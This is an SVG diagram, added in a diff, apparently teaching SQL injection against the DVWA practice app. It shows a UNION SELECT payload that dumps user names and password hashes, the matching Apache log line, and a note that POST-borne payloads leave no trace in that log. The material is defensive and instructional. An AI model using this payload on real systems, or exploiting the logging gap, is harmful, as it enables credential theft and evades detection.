@@ -1,0 +1,47 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1600 900" width="1600" height="900" role="img" aria-label="Diagram of one union payload in the id parameter: on the left the browser page with five user rows and their password hashes; on the right the Apache access log line for the same request on low, with the encoded payload inside the URI, and a note that from medium up the payload travels in the body and this line does not have it.">
+  <defs>
+    <linearGradient id="bg" x1="0" y1="0" x2="0" y2="1">
+      <stop offset="0" stop-color="#0a1120"/>
+      <stop offset="1" stop-color="#070c16"/>
+    </linearGradient>
+    <style>
+      .mono{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+      .label{font-size:19px;letter-spacing:3px;fill:#7dd3fc}
+      .code{font-size:21px;fill:#cbd5e1}
+      .dim{font-size:19px;fill:#8b9bb4}
+      .warn{font-size:21px;fill:#fbbf24}
+      .hit{font-size:21px;fill:#f87171}
+      .title{font-size:30px;fill:#e6edf7}
+      .sub{font-size:21px;fill:#93a3ba}
+    </style>
+  </defs>
+  <rect width="1600" height="900" fill="url(#bg)"/>
+  <g stroke="#16233b" stroke-width="1">
+    <path d="M0 60H1600M0 180H1600M0 300H1600M0 420H1600M0 540H1600M0 660H1600M0 780H1600"/>
+    <path d="M100 0V900M260 0V900M420 0V900M580 0V900M740 0V900M900 0V900M1060 0V900M1220 0V900M1380 0V900M1540 0V900"/>
+  </g>
+  <rect x="80" y="150" width="690" height="540" rx="18" fill="#0e1729" stroke="#24344f" stroke-width="2"/>
+  <rect x="830" y="150" width="690" height="540" rx="18" fill="#0e1729" stroke="#24344f" stroke-width="2"/>
+  <text class="mono label" x="120" y="205">BROWSER / WHAT CAME BACK</text>
+  <text class="mono code" x="120" y="265">id=1' UNION SELECT user, password</text>
+  <text class="mono code" x="120" y="297">FROM users-- -</text>
+  <text class="mono dim" x="120" y="345">ID: 1   First name: admin</text>
+  <text class="mono hit" x="120" y="383">Surname: 5f4dcc3b5aa765d61d8327deb882cf99</text>
+  <text class="mono dim" x="120" y="421">ID: 1   First name: gordonb</text>
+  <text class="mono hit" x="120" y="459">Surname: e99a18c428cb38d5f260853678922e03</text>
+  <text class="mono dim" x="120" y="497">... three more rows, one page, no error</text>
+  <text class="mono warn" x="120" y="565">one id in, every user out</text>
+  <text class="mono dim" x="120" y="603">the surname line is a password hash,</text>
+  <text class="mono dim" x="120" y="635">not a surname</text>
+  <text class="mono label" x="870" y="205">APACHE / THE LOG LINE, LOW</text>
+  <text class="mono code" x="870" y="265">192.168.1.5 - - [11/Dec/2026:18:01:13 +0000]</text>
+  <text class="mono code" x="870" y="303">"GET /DVWA/vulnerabilities/sqli/</text>
+  <text class="mono hit" x="890" y="341">?id=1%27+UNION+SELECT+user%2C</text>
+  <text class="mono hit" x="890" y="379">password+FROM+users--+- HTTP/1.1"</text>
+  <text class="mono code" x="870" y="417">200 1970 "-" "Mozilla/5.0 ..."</text>
+  <text class="mono warn" x="870" y="483">nine fields, and the payload in the uri</text>
+  <text class="mono dim" x="870" y="533">from medium up the value moves to the body,</text>
+  <text class="mono dim" x="870" y="565">and this line keeps the path and nothing else</text>
+  <text class="mono title" x="80" y="775">sql injection</text>
+  <text class="mono sub" x="80" y="820">the payload leaves a log line on low, and stops leaving one above it</text>
+</svg>
